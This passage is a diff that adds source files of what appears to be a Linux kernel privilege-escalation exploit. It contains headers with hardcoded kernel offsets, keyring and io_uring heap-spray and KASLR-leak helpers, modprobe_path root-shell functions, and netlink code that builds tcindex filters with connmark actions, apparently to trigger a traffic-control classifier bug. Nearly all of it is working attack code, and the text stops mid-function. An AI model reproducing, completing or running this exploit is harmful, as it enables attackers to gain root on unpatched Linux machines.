+#define ADD_ROUTE NLA_ALIGN(sizeof(struct nlmsghdr) + sizeof(struct rtmsg) + sizeof(struct nlattr)*2 + 4*2 + 256)
+
+#define ADD_CLASS NLA_ALIGN(sizeof(struct nlmsghdr) + sizeof(struct rtmsg) + sizeof(struct nlattr)*2 + 4*2 + 256)
+
+/* Qdisc */
+void rt_newqdisc(int, unsigned int, unsigned int);
+
+/* Class */
+void rt_getclass(int, unsigned int);
+void rt_addclass(int, unsigned int, unsigned int);
+void rt_delclass(int, unsigned int, unsigned int);
+
+/* cls_tcindex */
+void rt_addfilter(int, unsigned int, unsigned int, unsigned int);
+void rt_add_flow_filter(int, unsigned int, unsigned int);
+void rt_getfilter(int, unsigned int);
+void rt_setfilter(int, unsigned int);
+void rt_delfilter(int, unsigned int, unsigned int);
+
+void classify_tcindex();
+void start_echo_sv();
+
+/* chain */
+void rt_delchain(int, unsigned int);
+
+/* rtnetlink */
+int rt_getlink(int, char*);
+void rt_newlink(int, char*);
+void rt_dellink(int, char*);
+void rt_setlink(int, unsigned int);
+
+/* inet */
+void inet_newaddr(int,  unsigned int, unsigned int);
+void inet_dumpaddr(int,  unsigned int);
+
+/* route */
+void rt_addroute(int);
+void rt_cloneroute(int, unsigned int);
+
+#endif /* _CLASSIFIERS_H_ */
+''',
+    'inc/keyring.h': r'''#ifndef _KEYRING_H_
+#define _KEYRING_H_
+
+#include <stdint.h>
+#include <unistd.h>
+#include <sys/syscall.h>
+
+#include "setup.h"
+
+#define IO_RING_CTX_REF_FREE_OFFSET 0x3dfa00
+
+#define IO_RSRC_NODE_REF_ZERO_OFFSET 0x3e04f0
+
+#define KEY_DESC_MAX_SIZE 232
+
+#define PREFIX_BUF_LEN 16
+#define RCU_HEAD_LEN 16
+
+#define SPRAY_KEY_SIZE 2
+
+#define PHYSMAP_MASK 0xffffffff00000000
+
+struct keyring_payload {
+    uint8_t prefix[PREFIX_BUF_LEN];
+    uint8_t rcu_buf[RCU_HEAD_LEN];
+    unsigned short len;
+};
+
+struct leak {
+    long kaslr_base;
+    long physmap_base;
+};
+
+typedef int32_t key_serial_t;
+
+static inline key_serial_t add_key(const char *type, const char *description, const void *payload, size_t plen, key_serial_t ringid) {
+    return syscall(__NR_add_key, type, description, payload, plen, ringid);
+}
+
+static inline long keyctl(int operation, unsigned long arg2, unsigned long arg3, unsigned long arg4, unsigned long arg5) {
+    return syscall(__NR_keyctl, operation, arg2, arg3, arg4, arg5);
+}
+
+key_serial_t *spray_keyring(uint32_t spray_size);
+struct leak *get_keyring_leak(key_serial_t *id_buffer, uint32_t id_buffer_size);
+void release_keys(key_serial_t *id_buffer, uint32_t id_buffer_size);
+
+#endif /* _KEYRING_H_ */
+''',
+    'inc/local_netlink.h': r'''#define _LOCAL_NETLINK_H_
+
+#include <stdio.h>
+#include <stddef.h>
+#include <stdint.h>
+#include <linux/netlink.h>
+#include <linux/netfilter.h>
+#include <linux/netfilter/nf_tables.h>
+#include <linux/keyctl.h>
+#include <linux/unistd.h>
+#include <libnftnl/chain.h>
+#include <libnftnl/table.h>
+#include <libnftnl/rule.h>
+#include <libnftnl/set.h>
+#include <libnftnl/object.h>
+#include <libnftnl/expr.h>
+#include <libmnl/libmnl.h>
+
+void create_table(struct mnl_socket *, char *);
+void create_set(struct mnl_socket *, char *, char*);
+void create_obj(struct mnl_socket *, char *, char*);
+void del_obj(struct mnl_socket *, char *, char*);
+void get_obj( char *, char*);
+void create_table_with_data(struct mnl_socket *, char *, void *, size_t);
+char *dump_table(char *);
+void delete_table(struct mnl_socket *, char *);
+
+void cleanup_spray_tables(struct mnl_socket *);
+void tbl_append_name(char *);
+char *generate_rnd_name(void);
+''',
+    'inc/log.h': r'''#ifndef _LOG_H_
+#define _LOG_H_
+
+#include <stdlib.h>
+#include <unistd.h>
+
+
+#define errout(msg) do {perror("[-] " msg); exit(EXIT_FAILURE); } while(0)
+
+void hexdump(void *, unsigned int );
+
+#endif /* _LOG_H_ */
+''',
+    'inc/modprobe_path.h': r'''#ifndef _MODPROBE_H_
+#define _MODPROBE_H_
+
+void setup_modprobe_payload(void);
+void get_root_shell(void);
+void prepare_root_shell(void);
+
+#endif /* _MODPROBE_H_ */
+''',
+    'inc/rtnetlink.h': r'''#ifndef _RTNETLINK_H_
+#define _RTNETLINK_H_
+
+#include <stdint.h>
+#include <linux/netlink.h>
+
+#define NETLINK_RECEIVE_BUFFER_SIZE 4096
+#define NLA_BIN_SIZE(x) (sizeof(struct nlattr) + x)
+#define NLA_ATTR(attr) ((void *)attr + NLA_HDRLEN)
+
+
+/* Netlink attributes */
+struct nlattr *set_str8_attr(struct nlattr *, uint16_t, char *);
+struct nlattr *set_str_attr(struct nlattr *, uint16_t, char *);
+struct nlattr *set_binary_attr(struct nlattr *, uint16_t, uint8_t *, uint64_t);
+struct nlattr *set_nested_attr(struct nlattr *, uint16_t, uint16_t);
+struct nlattr *set_u32_attr(struct nlattr *, uint16_t, uint32_t);
+struct nlattr *set_u16_attr(struct nlattr *, uint16_t, uint16_t);
+struct nlattr *set_u8_attr(struct nlattr *, uint16_t, uint8_t);
+struct nlattr *set_u64_attr(struct nlattr *, uint16_t, uint64_t);
+struct nlattr *set_flag_attr(struct nlattr *, uint16_t);
+
+
+#endif /* _RTNETLINK_H_ */
+''',
+    'inc/setup.h': r'''#ifndef _SETUP_H_
+#define _SETUP_H_
+
+#include <stdlib.h>
+#include <unistd.h>
+
+#define DEF_CORE 2
+
+void assign_to_core(int core_id);
+int setup_sandbox(void);
+
+
+#endif /* _SETUP_H_ */
+''',
+    'inc/uring.h': r'''#ifndef _URING_H_
+#define _URING_H_
+
+#include <stdint.h>
+#include <unistd.h>
+#include <sys/syscall.h>
+#include <linux/io_uring.h>
+
+#define SPRAY_NB_ENTRIES 10
+
+struct fd_uring {
+    int fd;
+    struct io_uring_params *params;
+};
+
+static inline int io_uring_setup(uint32_t entries, struct io_uring_params *p) {
+    return syscall(__NR_io_uring_setup, entries, p);
+}
+
+static inline int io_uring_register(int fd, unsigned int opcode, void *arg, unsigned int nr_args) {
+    return syscall(__NR_io_uring_register, fd, opcode, arg, nr_args);
+}
+
+void spray_uring(uint32_t spray_size, struct fd_uring *fd_buffer);
+void release_uring(struct fd_uring *fd_buffer, uint32_t buffer_size);
+
+#endif /* _URING_H_ */
+''',
+    'src/cls.c': r'''
+#define _GNU_SOURCE
+#include <stdlib.h>
+#include <stdio.h>
+#include <arpa/inet.h>
+#include <stdint.h>
+#include <unistd.h>
+#include <linux/netfilter.h>
+#include <linux/netfilter/nfnetlink.h>
+#include <linux/netfilter/nf_tables.h>
+#include <string.h>
+#include <sys/socket.h>
+#include <sys/types.h>
+#include <linux/netlink.h>
+#include <linux/rtnetlink.h>
+#include <linux/netdevice.h>
+#include <string.h>
+#include <linux/if_ether.h>
+#include <linux/pkt_sched.h>
+#include <linux/pkt_cls.h>
+#include <linux/tc_act/tc_ct.h>
+#include <linux/tc_act/tc_connmark.h>
+#include <linux/if_tunnel.h>
+
+#include "rtnetlink.h"
+#include "cls.h"
+#include "log.h"
+#include "setup.h"
+
+
+/**
+ * start_echo_sv(): starting the TCP server for sending and receiving network package
+*/
+void start_echo_sv()
+{
+    int sfd = 0, sock = 0, r = 0, n = 0;
+    struct sockaddr_in address;
+    int opt = 1;
+    int addrlen = sizeof(address);
+    char buffer[1024] = {0};
+    char dev_name[] = "br0\0";
+
+    puts("\t[+] start server TCP");
+    if ((sfd = socket(AF_INET, SOCK_STREAM, 0)) == 0)
+        errout("socket");
+
+    address.sin_family = AF_INET;
+    address.sin_addr.s_addr = inet_addr(TRIG_HOST);
+    address.sin_port = htons(TRIG_PORT);
+
+    if (bind(sfd, (struct sockaddr *)&address, sizeof(address)) < 0)
+        errout("bind");
+
+    printf("\t[+] bind done at: %s:%d\n", TRIG_HOST, TRIG_PORT);
+    if (listen(sfd, 3) < 0)
+        errout("listen");
+
+    if ((sock = accept(sfd, (struct sockaddr *)&address, (socklen_t *)&addrlen)) < 0)
+        errout("accept");
+
+    r = read(sock, buffer, 4);
+    printf("\t[*] recv buffer: %s\n", buffer);
+
+    /* write: echo the input string back to the client */
+    n = write(sock, buffer, r);
+    if (n < 0)
+        errout("ERROR writing to socket");
+    // sleep(2);
+
+    close(sock);
+    close(sfd);
+
+    return;
+}
+
+/**
+ * classify_tcindex(): starting client for sending and receiving network package
+*/
+void classify_tcindex()
+{
+    int sockfd = 0, connfd = 0;
+    struct sockaddr_in servaddr, cli;
+    char buff[] = "AAAA\0";
+    char dev_name[] = "br0\0";
+    uint32_t optval = 12;
+
+    sleep(3);
+    bzero(&servaddr, sizeof(servaddr));
+    bzero(&cli, sizeof(cli));
+
+    printf("\t[+] Connecting to %s:%d...\n", TRIG_HOST, TRIG_PORT);
+
+    sockfd = socket(AF_INET, SOCK_STREAM, 0);
+    if (sockfd == -1)
+        errout("socket");
+
+    if (setsockopt(sockfd, IPPROTO_IP, IP_TOS, &optval, sizeof(optval)))
+        errout("setsockopt");
+
+    servaddr.sin_family = AF_INET;
+    servaddr.sin_addr.s_addr = inet_addr(TRIG_HOST);
+    servaddr.sin_port = htons(TRIG_PORT);
+
+    if (connect(sockfd, (struct sockaddr *)&servaddr, sizeof(servaddr)) != 0)
+        errout("connect");
+
+    printf("\t[+] send buffer: %s\n", buff);
+    write(sockfd, buff, strlen(buff));
+
+    close(sockfd);
+
+    return;
+}
+/**
+ * rt_addfilter(): create a new tcindex filter operations
+ * @sock: socket bound to the route table netlink
+ * @link_id: identify id of the link network
+ * @hash_value: value for TCA_TCINDEX_HASH atribute
+ * @handle: filter handle, using for identify in the list of many filers
+ */
+void rt_addfilter(int sock, unsigned int link_id, unsigned int hash_value, unsigned int handle)
+{
+    struct msghdr msg;
+    struct sockaddr_nl dest_snl;
+    struct iovec iov[3];
+    struct nlmsghdr *nlh;
+    struct nlattr *tca;
+    struct tcmsg *t;
+    int prio, proto;
+    char kind_name[] = "tcindex\0";
+    char act_kind[] = "connmark\0";
+    uint64_t cookie[4] = {0x11};
+    struct tc_connmark parms;
+
+    assign_to_core(DEF_CORE);
+
+    puts("[+] rt_addfilter");
+    /* Destination preparation */
+    memset(&dest_snl, 0, sizeof(struct sockaddr_nl));
+    dest_snl.nl_family = AF_NETLINK;
+    memset(&msg, 0, sizeof(msg));
+
+    /* route table netlink table message preparation */
+    nlh = (struct nlmsghdr *)malloc(CLS_SIZE);
+    if (!nlh)
+        errout("rt_addfilter malloc");
+
+    memset(nlh, 0, CLS_SIZE);
+    nlh->nlmsg_len = CLS_SIZE;
+    nlh->nlmsg_type = RTM_NEWTFILTER; // tc_new_tfilter
+    nlh->nlmsg_pid = getpid();
+    nlh->nlmsg_flags = NLM_F_CREATE | NLM_F_REQUEST; // need NLM_F_REQUEST flag
+    nlh->nlmsg_seq = 0;
+
+    /* route table data */
+    // Attribute failed policy validation
+    t = NLMSG_DATA(nlh);
+    prio = 1;
+    proto = 0x300; // cmp    ax, 0x300 -> ETH_P_ALL
+    t->tcm_info = (prio << 16) | (proto); // prio | protocol
+    t->tcm_parent = 0x10000;              // 1:0 handle qdisc 0x10000 ->clid = tcm->tcm_parent; classid
+    t->tcm_handle = handle; // handle => f->key
+    /* Found link */
+
+    t->tcm_ifindex = link_id; // TCM_IFINDEX_MAGIC_BLOCK
+    t->tcm_family = AF_INET; // family -> inet control ?
+
+    memset(&parms, 0, sizeof(struct tc_ct));
+    /* prepare asociated attribute */
+    tca = (void *)t + NLMSG_ALIGN(sizeof(struct tcmsg));
+    tca = set_str_attr(tca, TCA_KIND, kind_name);
+    tca = set_nested_attr(tca, TCA_OPTIONS, EXTS_SIZE);    // options
+    tca = set_u32_attr(tca, TCA_TCINDEX_HASH, htonl(hash_value));
+    tca = set_u32_attr(tca, TCA_TCINDEX_SHIFT, htonl(4));
+    tca = set_u16_attr(tca, TCA_TCINDEX_MASK, 8); // p->hash > (p->mask >> p->shift);
+    tca = set_u32_attr(tca, TCA_TCINDEX_CLASSID, htonl(0x10001));
+    /* Action 0 */
+    tca = set_nested_attr(tca, TCA_TCINDEX_ACT, ACT_SIZE); // action
+    tca = set_nested_attr(tca, 1, ACT_OPS_SIZE);           // action ops
+    tca = set_str_attr(tca, TCA_ACT_KIND, act_kind);       // ct ops => static struct tc_action_ops act_ct_ops = {
+    // tca = set_binary_attr(tca, TCA_ACT_COOKIE, cookie, 0x20); // memdup cookie
+    tca = set_nested_attr(tca, TCA_ACT_OPTIONS, ACT_INIT_SIZE); // act option init => a_o->init(net, tb[TCA_ACT_OPTIONS]
+    parms.index = 12;
+    tca = set_binary_attr(tca, TCA_CONNMARK_PARMS, (uint8_t *)&parms, sizeof(struct tc_connmark));
+
+
+    /* IOV preparation */
+    memset(iov, 0, sizeof(struct iovec) * 3);
+    iov[0].iov_base = (void *)nlh;
+    iov[0].iov_len = nlh->nlmsg_len;
+
+    /* Message header preparation */
+    msg.msg_name = (void *)&dest_snl;
+    msg.msg_namelen = sizeof(struct sockaddr_nl); // tc_new_tfilter
+    msg.msg_iov = iov;
+    msg.msg_iovlen = 1;
+
+    sendmsg(sock, &msg, 0);
+
+    /* Free used structures */
+    free(nlh);
+}
+
+/**
+ * rt_add_flow_filter(): create a new flow filter operations
+ * @sock: socket bound to the route table netlink
+ * @link_id: identify id of the link network
+ * @handle: filter handle, using for identify in the list of many filers
+ */
+void rt_add_flow_filter(int sock, unsigned int link_id, unsigned int handle)
+{
+    struct msghdr msg;
+    struct sockaddr_nl dest_snl;
+    struct iovec iov[3];
+    struct nlmsghdr *nlh;
+    struct nlattr *tca;
+    struct tcmsg *t;
+    int prio, proto;
+    char kind_name[] = "flow\0";
+
+    assign_to_core(DEF_CORE);
+
+    puts("[+] rt_add_flow_filter");
+    /* Destination preparation */
+    memset(&dest_snl, 0, sizeof(struct sockaddr_nl));
+    dest_snl.nl_family = AF_NETLINK;
+    memset(&msg, 0, sizeof(msg));
+
+    /* route table netlink table message preparation */
+    nlh = (struct nlmsghdr *)malloc(CLS_SIZE);
+    if (!nlh)
+        errout("rt_add_flow_filter malloc");
+
+    memset(nlh, 0, CLS_SIZE);
+    nlh->nlmsg_len = CLS_SIZE;
+    nlh->nlmsg_type = RTM_NEWTFILTER; // tc_new_tfilter
+    nlh->nlmsg_pid = getpid();
+    nlh->nlmsg_flags = NLM_F_CREATE | NLM_F_REQUEST; // need NLM_F_REQUEST flag
+    nlh->nlmsg_seq = 0;
+
+    /* route table data */
+    // Attribute failed policy validation
+    t = NLMSG_DATA(nlh);
+    prio = 1;
+    proto = 0x300; // cmp    ax, 0x300 -> ETH_P_ALL
+    t->tcm_info = (prio << 16) | (proto); // prio | protocol
+    t->tcm_parent = 0x10000;              // 1:0 handle qdisc 0x10000 ->clid = tcm->tcm_parent; classid
+    t->tcm_handle = handle; // handle => f->key
+    /* Found link */
+
+    t->tcm_ifindex = link_id; // TCM_IFINDEX_MAGIC_BLOCK
+    t->tcm_family = AF_INET; // family -> inet control ?
+
+    /* prepare asociated attribute */
+    tca = (void *)t + NLMSG_ALIGN(sizeof(struct tcmsg));
+    tca = set_str_attr(tca, TCA_KIND, kind_name);
+    tca = set_nested_attr(tca, TCA_OPTIONS, EXTS_SIZE);    // options
+    tca = set_u32_attr(tca, TCA_FLOW_KEYS, htonl(16));
+    tca = set_u32_attr(tca, TCA_FLOW_MODE, htonl(1));
+
+
+    /* IOV preparation */
+    memset(iov, 0, sizeof(struct iovec) * 3);
+    iov[0].iov_base = (void *)nlh;
+    iov[0].iov_len = nlh->nlmsg_len;
+
+    /* Message header preparation */
+    msg.msg_name = (void *)&dest_snl;
+    msg.msg_namelen = sizeof(struct sockaddr_nl); // tc_new_tfilter
+    msg.msg_iov = iov;
+    msg.msg_iovlen = 1;
+
+    sendmsg(sock, &msg, 0);
+
+    /* Free used structures */
+    free(nlh);
+}
+
+/**
+ * rt_getfilter(): get tcindex filter operations
+ * @sock: socket bound to the route table netlink
+ * @link_id: identify id of the link network
+ */
+void rt_getfilter(int sock, unsigned int link_id)
+{
+    struct msghdr msg;
+    struct sockaddr_nl dest_snl;
+    struct iovec iov[3];
+    struct nlmsghdr *nlh;
+    struct nlattr *tca;
+    struct tcmsg *t;
+    int prio, proto, ret;
+    char buf_recv[1024];
+
+    puts("[+] rt_getfilter");
+    /* Destination preparation */
+    memset(&dest_snl, 0, sizeof(struct sockaddr_nl));
+    dest_snl.nl_family = AF_NETLINK;
+    memset(&msg, 0, sizeof(msg));
+
+    /* route table netlink table message preparation */
+    nlh = (struct nlmsghdr *)malloc(CLS_SIZE);
+    if (!nlh)
+        errout("rt_getfilter malloc");
+
+    memset(nlh, 0, CLS_SIZE);
+    nlh->nlmsg_len = CLS_SIZE;
+    nlh->nlmsg_type = RTM_GETTFILTER; // tc_new_tfilter
+    nlh->nlmsg_pid = getpid();
+    nlh->nlmsg_flags = NLM_F_CREATE | NLM_F_REQUEST; // need NLM_F_REQUEST flag
+    nlh->nlmsg_seq = 0;
+
+    /* route table data */
+    // Attribute failed policy validation
+    t = NLMSG_DATA(nlh);
+    prio = 1;
+    proto = 0x300; // cmp    ax, 0x300 -> ETH_P_ALL
+    t->tcm_info = (prio << 16) | (proto); // prio | protocol
+    t->tcm_parent = 0x10000;   
+    t->tcm_handle = 1; // handle => f->key
+    /* Found link */
+
+    t->tcm_ifindex = link_id;
+    t->tcm_family = AF_INET;
+
+    /* prepare asociated attribute */
+    tca = (void *)t + NLMSG_ALIGN(sizeof(struct tcmsg));
+
+
+    /* IOV preparation */
+    memset(iov, 0, sizeof(struct iovec) * 3);
+    iov[0].iov_base = (void *)nlh;
+    iov[0].iov_len = nlh->nlmsg_len;
+
+    /* Message header preparation */
+    msg.msg_name = (void *)&dest_snl;
+    msg.msg_namelen = sizeof(struct sockaddr_nl); // tc_new_tfilter
+    msg.msg_iov = iov;
+    msg.msg_iovlen = 1;
+
+    sendmsg(sock, &msg, 0);
+
+    /* receive message */
+    iov[0].iov_base = (void *)buf_recv;
+    iov[0].iov_len = BUF_SIZE;
+    memset(&msg, 0, sizeof(msg));
+    msg.msg_name = (void *)&dest_snl;
+    msg.msg_namelen = sizeof(struct sockaddr_nl);
+    msg.msg_iov = iov;
+    msg.msg_iovlen = 1;
+
+    ret = recvmsg(sock, &msg, 0);
+    if (ret == -1)
+        errout("recvmsg");
+
+    hexdump(buf_recv, 0x200);
+
+    /* Free used structures */
+    free(nlh);
+
+}
+
+/**
+ * rt_delfilter(): delete tcindex filter operations
+ * @sock: socket bound to the route table netlink
+ * @link_id: identify id of the link network
+ * @handle: filter handle, using for identify in the list of many filers
+ */
+void rt_delfilter(int sock, unsigned int link_id, unsigned int handle)
+{
+    struct msghdr msg;
+    struct sockaddr_nl dest_snl;
+    struct iovec iov[3];
+    struct nlmsghdr *nlh;
+    struct nlattr *tca;
+    struct tcmsg *t;
+    int prio, proto;
+    char kind_name[] = "tcindex\0";
+    char act_kind[] = "connmark\0";
+    uint64_t cookie[4] = {0x11};
+    struct tc_connmark parms;
+
+    assign_to_core(DEF_CORE);
+
+    puts("[+] rt_delfilter");
+    /* Destination preparation */
+    memset(&dest_snl, 0, sizeof(struct sockaddr_nl));
+    dest_snl.nl_family = AF_NETLINK;
+    memset(&msg, 0, sizeof(msg));
+
+    /* route table netlink table message preparation */
+    nlh = (struct nlmsghdr *)malloc(CLS_SIZE);
+    if (!nlh)
+        errout("rt_delfilter malloc");
+
+    memset(nlh, 0, CLS_SIZE);
+    nlh->nlmsg_len = CLS_SIZE;
+    nlh->nlmsg_type = RTM_DELTFILTER; // tc_del_tfilter
+    nlh->nlmsg_pid = getpid();
+    nlh->nlmsg_flags = NLM_F_REQUEST; // need NLM_F_REQUEST flag
+    nlh->nlmsg_seq = 0;
+
+    /* route table data */
+    // Attribute failed policy validation
+    t = NLMSG_DATA(nlh);
+    prio = 1;
+    proto = 0x300; // cmp    ax, 0x300 -> ETH_P_ALL
+    t->tcm_info = (prio << 16) | (proto); // prio | protocol
+    t->tcm_parent = 0x10000;              // 1:0 handle qdisc 0x10000 ->clid = tcm->tcm_parent; classid
+    t->tcm_handle = handle; // handle => f->key
+    /* Found link */
+
+    t->tcm_ifindex = link_id; // TCM_IFINDEX_MAGIC_BLOCK
+    t->tcm_family = AF_INET; // family -> inet control ?
+
+    memset(&parms, 0, sizeof(struct tc_ct));
+    /* prepare asociated attribute */
+    tca = (void *)t + NLMSG_ALIGN(sizeof(struct tcmsg));
+    tca = set_str_attr(tca, TCA_KIND, kind_name);
+    tca = set_nested_attr(tca, TCA_OPTIONS, EXTS_SIZE);    // options
+    tca = set_u32_attr(tca, TCA_TCINDEX_HASH, htonl(0x3));
+    tca = set_u32_attr(tca, TCA_TCINDEX_SHIFT, htonl(0x3));
+    tca = set_u16_attr(tca, TCA_TCINDEX_MASK, htons(8)); // p->hash > (p->mask >> p->shift);
+    tca = set_u32_attr(tca, TCA_TCINDEX_CLASSID, htonl(0x10001));
+    /* Action 0 */
+    tca = set_nested_attr(tca, TCA_TCINDEX_ACT, ACT_SIZE); // action
+    tca = set_nested_attr(tca, 1, ACT_OPS_SIZE);           // action ops
+    tca = set_str_attr(tca, TCA_ACT_KIND, act_kind);       // ct ops => static struct tc_action_ops act_ct_ops = {
+    // tca = set_binary_attr(tca, TCA_ACT_COOKIE, cookie, 0x20); // memdup cookie
+    tca = set_nested_attr(tca, TCA_ACT_OPTIONS, ACT_INIT_SIZE); // act option init => a_o->init(net, tb[TCA_ACT_OPTIONS]
+    parms.index = 12;
+    tca = set_binary_attr(tca, TCA_CONNMARK_PARMS, (uint8_t *)&parms, sizeof(struct tc_connmark));
+
+    /* IOV preparation */
+    memset(iov, 0, sizeof(struct iovec) * 3);
+    iov[0].iov_base = (void *)nlh;
+    iov[0].iov_len = nlh->nlmsg_len;
+
+    /* Message header preparation */
+    msg.msg_name = (void *)&dest_snl;
+    msg.msg_namelen = sizeof(struct sockaddr_nl); // tc_new_tfilter
+    msg.msg_iov = iov;
+    msg.msg_iovlen = 1;
+
+    sendmsg(sock, &msg, 0);
+
+    /* Free used structures */
+    free(nlh);
+}
+
+/**
+ * rt_setfilter(): set tcindex filter operations
+ * @sock: socket bound to the route table netlink
+ * @link_id: identify id of the link network
+ */
+void rt_setfilter(int sock, unsigned int link_id)
+{
+    struct msghdr msg;
+    struct sockaddr_nl dest_snl;
+    struct iovec iov[3];
+    struct nlmsghdr *nlh;
+    struct nlattr *tca;
+    struct tcmsg *t;
+    int prio, proto;
+    char kind_name[] = "tcindex\0";
+    char act_kind[] = "connmark\0";
+    uint64_t cookie[4] = {0x11};
+    struct tc_connmark parms;
+
+    printf("[+] rt_setfilter link_id:%d\n", link_id);
+    /* Destination preparation */
+    memset(&dest_snl, 0, sizeof(struct sockaddr_nl));
+    dest_snl.nl_family = AF_NETLINK;
+    memset(&msg, 0, sizeof(msg));
+
+    /* route table netlink table message preparation */
+    nlh = (struct nlmsghdr *)malloc(CLS_SIZE);
+    if (!nlh)
+        errout("rt_setfilter malloc");
+
+    memset(nlh, 0, CLS_SIZE);
+    nlh->nlmsg_len = CLS_SIZE;
+    nlh->nlmsg_type = RTM_NEWTFILTER; // tc_new_tfilter
+    nlh->nlmsg_pid = getpid();
+    nlh->nlmsg_flags = NLM_F_REQUEST; // need NLM_F_REQUEST flag
+    nlh->nlmsg_seq = 0;
+
+    /* route table data */
+    // Attribute failed policy validation
+    t = NLMSG_DATA(nlh);
+    prio = 1;
+    proto = 0x300; // cmp    ax, 0x300 -> ETH_P_ALL
+    t->tcm_info = (prio << 16) | (proto); // prio | protocol
+    t->tcm_parent = 0x10000;              // 1:0 handle qdisc 0x10000
+    t->tcm_handle = 1; // handle => f->key
+    /* Found link */
+
+    t->tcm_ifindex = link_id; // TCM_IFINDEX_MAGIC_BLOCK
+    t->tcm_family = AF_INET; // family -> inet control ?
+
+    memset(&parms, 0, sizeof(struct tc_ct));
+    /* prepare asociated attribute */
+    tca = (void *)t + NLMSG_ALIGN(sizeof(struct tcmsg));
+    tca = set_str_attr(tca, TCA_KIND, kind_name);
+    // set_u32_attr(tca, TCA_CHAIN, 0xcafe);
+    tca = set_nested_attr(tca, TCA_OPTIONS, EXTS_SIZE);    // options
+    tca = set_nested_attr(tca, TCA_TCINDEX_ACT, ACT_SIZE); // action
+    tca = set_nested_attr(tca, 1, ACT_OPS_SIZE);           // action ops
+    tca = set_str_attr(tca, TCA_ACT_KIND, act_kind);       // ct ops => static struct tc_action_ops act_ct_ops = {
+    // tca = set_binary_attr(tca, TCA_ACT_COOKIE, cookie, 0x20); // memdup cookie
+    tca = set_nested_attr(tca, TCA_ACT_OPTIONS, ACT_INIT_SIZE); // act option init => a_o->init(net, tb[TCA_ACT_OPTIONS]
+    parms.index = 12;
+    tca = set_binary_attr(tca, TCA_CT_PARMS, (uint8_t *)&parms, sizeof(struct tc_connmark));
+
+    /* IOV preparation */
+    memset(iov, 0, sizeof(struct iovec) * 3);
+    iov[0].iov_base = (void *)nlh;
+    iov[0].iov_len = nlh->nlmsg_len;
+
+    /* Message header preparation */
+    msg.msg_name = (void *)&dest_snl;
+    msg.msg_namelen = sizeof(struct sockaddr_nl); // tc_new_tfilter
+    msg.msg_iov = iov;
+    msg.msg_iovlen = 1;
+
+    sendmsg(sock, &msg, 0);
+
+    /* Free used structures */
+    free(nlh);
+}
+
+/**
+ * rt_getlink(): get link information 
+ * @sock: socket bound to the route table netlink
+ * @link_name: name of the link (eth0, enp0s33, lo, tunl0, etc)
+*/
+int rt_getlink(int sock, char *link_name)
+{
+    struct msghdr msg;
+    struct sockaddr_nl dest_snl;
+    struct iovec iov[3];
+    struct nlmsghdr *nlh;
+    struct nlattr *tb;
+    struct ifinfomsg *ifm;
+    int prio, proto, ret;
+    char buf_recv[BUF_SIZE];
+
+    printf("[+] get_link: %s\n", link_name);
+    /* Destination preparation */
+    memset(&dest_snl, 0, sizeof(struct sockaddr_nl));
+    dest_snl.nl_family = AF_NETLINK;
+    memset(&msg, 0, sizeof(msg));
+
+    /* route table netlink table message preparation */
+    nlh = (struct nlmsghdr *)malloc(LINK_SIZE);
+    if (!nlh)
+        errout("rt_getlink malloc");
+
+    memset(nlh, 0, LINK_SIZE);
+    nlh->nlmsg_len = LINK_SIZE;
+    nlh->nlmsg_type = RTM_GETLINK; // rtnl_getlink
+    nlh->nlmsg_pid = getpid();
+    nlh->nlmsg_flags = NLM_F_REQUEST; // need NLM_F_REQUEST flag
+    nlh->nlmsg_seq = 0;
+
+    /* route table data */
+    // infomation
+    ifm = NLMSG_DATA(nlh);
+    ifm->ifi_family = AF_INET;
+
+    /* prepare asociated attribute */
+    tb = (void *)nlh + NLMSG_SPACE(sizeof(struct ifinfomsg));
+    tb = set_str_attr(tb, IFLA_IFNAME, link_name);
+    // set_u32_attr(tb, TCA_CHAIN, 0xcafe);
+
+    /* IOV preparation */
+    memset(iov, 0, sizeof(struct iovec) * 3);
+    iov[0].iov_base = (void *)nlh;
+    iov[0].iov_len = nlh->nlmsg_len;
+
+    /* Message header preparation */
+    msg.msg_name = (void *)&dest_snl;
+    msg.msg_namelen = sizeof(struct sockaddr_nl);
+    msg.msg_iov = iov;
+    msg.msg_iovlen = 1;
+
+    sendmsg(sock, &msg, 0);
+
+    /* receive message */
+    iov[0].iov_base = (void *)buf_recv;
+    iov[0].iov_len = BUF_SIZE;
+    memset(&msg, 0, sizeof(msg));
+    msg.msg_name = (void *)&dest_snl;
+    msg.msg_namelen = sizeof(struct sockaddr_nl);
+    msg.msg_iov = iov;
+    msg.msg_iovlen = 1;
+
+    ret = recvmsg(sock, &msg, 0);
+    if (ret == -1)
+        errout("recvmsg");
+
+    // hexdump(buf_recv, 0x200);
+    ifm = NLMSG_DATA(buf_recv);
+    printf("[+] ifi_index: 0x%x\n", ifm->ifi_index);
+
+    /* Free used structures */
+    free(nlh);
+
+    /* Receive message */
+    return ifm->ifi_index;
+}
+
+/**
+ * rt_newlink(): create new link 
+ * @sock: socket bound to the route table netlink
+ * @link_name: name of the new link, maximum size is 16
+*/
+void rt_newlink(int sock, char *link_name)
+{
+    struct msghdr msg;
+    struct sockaddr_nl dest_snl;
+    struct iovec iov[3];
+    struct nlmsghdr *nlh;
+    struct nlattr *tb;
+    struct ifinfomsg *ifm;
+    int prio, proto, ret;
+    char kind_ops[] = "bridge\0"; // bridge veth
+    char buf_recv[BUF_SIZE];
+
+    printf("[+] new_link: %s\n", link_name);
+    /* Destination preparation */
+    memset(&dest_snl, 0, sizeof(struct sockaddr_nl));
+    dest_snl.nl_family = AF_NETLINK;
+    memset(&msg, 0, sizeof(msg));
+
+    /* route table netlink table message preparation */
+    nlh = (struct nlmsghdr *)malloc(LINK_SIZE);
+    if (!nlh)
+        errout("rt_newlink malloc");
+
+    memset(nlh, 0, LINK_SIZE);
+    nlh->nlmsg_len = LINK_SIZE;
+    nlh->nlmsg_type = RTM_NEWLINK; // rtnl_newlink
+    nlh->nlmsg_pid = getpid();
+    nlh->nlmsg_flags = NLM_F_REQUEST | NLM_F_CREATE; // need NLM_F_REQUEST flag
+    nlh->nlmsg_seq = 0;
+
+    /* route table data */
+    // infomation
+    ifm = NLMSG_DATA(nlh);
+    ifm->ifi_family = AF_INET;
+    ifm->ifi_index = 12;
+    ifm->ifi_flags = IFF_UP | IFF_MULTICAST | IFF_DEBUG;
+
+    /* prepare asociated attribute */
+    tb = (void *)nlh + NLMSG_SPACE(sizeof(struct ifinfomsg));
+    tb = set_u8_attr(tb, IFLA_OPERSTATE, IF_OPER_UP);
+    tb = set_str_attr(tb, IFLA_IFNAME, link_name);
+    tb = set_nested_attr(tb, IFLA_LINKINFO, LINKINFO_SIZE);
